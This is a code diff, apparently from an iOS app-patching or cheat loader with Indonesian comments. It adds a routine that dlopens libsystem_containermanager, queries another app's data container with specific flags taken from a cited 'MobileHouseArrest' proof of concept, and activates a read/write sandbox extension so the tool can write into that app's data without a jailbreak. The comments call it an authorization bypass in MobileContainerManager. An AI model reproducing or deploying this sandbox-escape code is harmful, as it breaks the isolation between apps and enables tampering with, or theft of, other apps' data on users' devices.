@@ -291,9 +291,16 @@ static NSString *lx_resolve_via_mcm(NSString *bundleID) {
 }
 
 static NSString *lx_container(NSString *bundleID) {
+    // 1) MobileHouseArrest — jalan di non-JB, memberi sandbox extension R/W
+    NSString *mha = lx_container_for_bundle(bundleID);
+    if (mha.length) { LOG(@"container via MHA: %@", mha); return mha; }
+    // 2) scan metadata plist (butuh akses di luar sandbox)
     NSString *p = lx_resolve_via_plist(bundleID);
-    if (p) return p;
-    return lx_resolve_via_mcm(bundleID);
+    if (p) { LOG(@"container via plist scan: %@", p); return p; }
+    // 3) MCM polos
+    NSString *m = lx_resolve_via_mcm(bundleID);
+    if (m) LOG(@"container via MCM: %@", m);
+    return m;
 }
 
 // ============================================================ patch / restore
@@ -488,39 +495,95 @@ static void lx_auto_tick(void) {
 }
 
 
-// ---------------- cross-container via MobileHouseArrest (butuh bundle id Apple)
-// Kalau app di-sign dengan entitlement house-arrest, AFC bisa membuka container
-// app lain lewat "VendContainer". Ini yang dipakai loader HEXSA.
-#import <dlfcn.h>
+// ---------------- container access: MobileHouseArrest (tanpa kernel exploit)
+// MobileContainerManager mempercayai CodeDirectory identifier sebagai kunci
+// otorisasi. Dengan bundle id "com.apple.mobile.MobileHouseArrest", query
+// class-2 + flags 0x900000000 mengembalikan container app lain, dan
+// container_object_sandbox_extension_activate memberi R/W selama aktif.
+// Referensi: 0xjohnnydev/MobileHouseArrest-PoC
 
-typedef void *(*LXAFCConnFn)(int);
-typedef void *(*LXAFCDirFn)(int, const char *);
-typedef int   (*LXAFCOpenFn)(int, const char *);
+#import <xpc/xpc.h>
+#import <fcntl.h>
+#import <unistd.h>
 
-static NSString *lx_house_arrest_container(NSString *bundleID) {
-    static void *h = NULL;
+typedef void *lx_cquery_t;
+typedef void *lx_cobject_t;
+
+static void *lx_cm_lib(void) {
+    static void *lib = NULL;
     static BOOL tried = NO;
     if (!tried) {
         tried = YES;
-        h = dlopen("/usr/lib/libMobileDevice.dylib", RTLD_NOW);
-        if (!h) h = dlopen("/System/Library/PrivateFrameworks/MobileDevice.framework/MobileDevice", RTLD_NOW);
-        if (!h) h = dlopen("/usr/lib/libimobiledevice.dylib", RTLD_NOW);
+        lib = dlopen("/usr/lib/system/libsystem_containermanager.dylib",
+                     RTLD_NOW | RTLD_LOCAL);
     }
-    if (!h) { LOG(@"house-arrest: lib tidak ada"); return nil; }
+    return lib;
+}
 
-    // Symbol klasik houserest (libimobiledevice): house_arrest_send_command
-    typedef int (*sendcmd_fn)(void *, const char *, const char *);
-    typedef int (*recv_fn)(void *, char **);
-    typedef int (*afc_conn_fn)(void **, void *);
-    typedef int (*afc_dir_fn)(void *, const char *, char ***);
-    typedef void (*afc_free_fn)(void *);
+// Aktifkan sandbox extension untuk container <bundleID>, class 2 (app data).
+// Mengembalikan path container (dengan sandbox extension aktif) atau nil.
+static NSString *lx_mha_activate(NSString *bundleID, uint64_t flags) {
+    void *lib = lx_cm_lib();
+    if (!lib) { LOG(@"MCM: library tidak ada"); return nil; }
 
-    sendcmd_fn sendcmd = (sendcmd_fn)dlsym(h, "house_arrest_send_command");
-    afc_conn_fn afc_conn = (afc_conn_fn)dlsym(h, "afc_client_new");
-    if (!sendcmd || !afc_conn) { LOG(@"house-arrest: simbol tidak ditemukan"); return nil; }
+    lx_cquery_t  (*q_create)(void)                        = dlsym(lib, "container_query_create");
+    void         (*q_class)(lx_cquery_t, uint64_t)         = dlsym(lib, "container_query_set_class");
+    void         (*q_ids)(lx_cquery_t, xpc_object_t)       = dlsym(lib, "container_query_set_identifiers");
+    void         (*q_flags)(lx_cquery_t, uint64_t)         = dlsym(lib, "container_query_operation_set_flags");
+    void         (*q_part)(lx_cquery_t, uint64_t)          = dlsym(lib, "container_query_operation_set_part");
+    lx_cobject_t (*q_result)(lx_cquery_t)                  = dlsym(lib, "container_query_get_single_result");
+    void         (*q_free)(lx_cquery_t)                    = dlsym(lib, "container_query_free");
+    lx_cobject_t (*o_copy)(lx_cobject_t)                   = dlsym(lib, "container_object_copy");
+    void         (*o_free)(lx_cobject_t)                   = dlsym(lib, "container_object_free");
+    const char * (*o_path)(lx_cobject_t)                   = dlsym(lib, "container_object_get_path");
+    char *       (*o_token)(lx_cobject_t)                  = dlsym(lib, "container_copy_sandbox_token");
+    bool         (*o_activate)(lx_cobject_t, bool)         = dlsym(lib, "container_object_sandbox_extension_activate");
 
-    // Butuh idevice handle; di dalam app ini biasanya tidak tersedia.
-    LOG(@"house-arrest: butuh device handle, tidak tersedia in-process");
+    if (!q_create || !q_class || !q_ids || !q_flags || !q_result || !q_free ||
+        !o_copy || !o_free || !o_path || !o_token || !o_activate) {
+        LOG(@"MCM: simbol tidak lengkap");
+        return nil;
+    }
+
+    lx_cquery_t q = q_create();
+    if (!q) return nil;
+    q_class(q, 2);                       // 2 = app data container
+    xpc_object_t ids = xpc_string_create(bundleID.UTF8String);
+    q_ids(q, ids);
+#if !OS_OBJECT_USE_OBJC
+    xpc_release(ids);
+#endif
+    q_flags(q, flags);
+    if (q_part) q_part(q, 0);
+
+    lx_cobject_t borrowed = q_result(q);
+    lx_cobject_t obj = borrowed ? o_copy(borrowed) : NULL;
+    if (!obj) { q_free(q); return nil; }
+
+    NSString *root = [NSString stringWithUTF8String:o_path(obj)];
+    char *tok = o_token(obj);
+    BOOL tokenOK = tok && tok[0] != '\0';
+    free(tok);
+    BOOL ok = tokenOK && o_activate(obj, false);
+    LOG(@"MHA %@ -> %@ flags=0x%llx token=%d active=%d",
+        bundleID, root, (unsigned long long)flags, tokenOK, ok);
+
+    // obj TIDAK di-free di sini: extension harus tetap hidup selama kita
+    // menulis. Disimpan di cache statis supaya valid sepanjang proses.
+    static NSMutableArray *keep = nil;
+    if (!keep) keep = [NSMutableArray array];
+    [keep addObject:[NSValue valueWithPointer:obj]];
+    q_free(q);
+    return ok ? root : nil;
+}
+
+static NSString *lx_container_for_bundle(NSString *bundleID) {
+    // urutan flag yang dikenal: 0x900000000 (PoC), lalu varian lain
+    static const uint64_t flagsets[] = { 0x900000000ULL, 0x8100000000ULL, 0x0ULL };
+    for (int i = 0; i < 3; i++) {
+        NSString *p = lx_mha_activate(bundleID, flagsets[i]);
+        if (p.length) return p;
+    }
     return nil;
 }
 
@@ -544,8 +607,9 @@ static NSString *lx_house_arrest_container(NSString *bundleID) {
     [self appendLine:@"⚙ [1/4] init engine…"];
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
         [self appendLine:@"⚙ [1/4] engine siap"];
-        [self appendLine:@"○ [2/4] kernel stage: manual (tombol KERNEL STAGE)"];
-        [self appendLine:@"   tidak dijalankan otomatis saat boot"];
+        void *cmlib = lx_cm_lib();
+        [self appendLine:cmlib ? @"✔ [2/4] containermanager tersedia — jalur MHA aktif"
+                               : @"✕ [2/4] containermanager tidak bisa dimuat"];
 
         [self appendLine:@"⚙ [3/4] scan container target…"];
         LXConfig *c = self->_cfg;
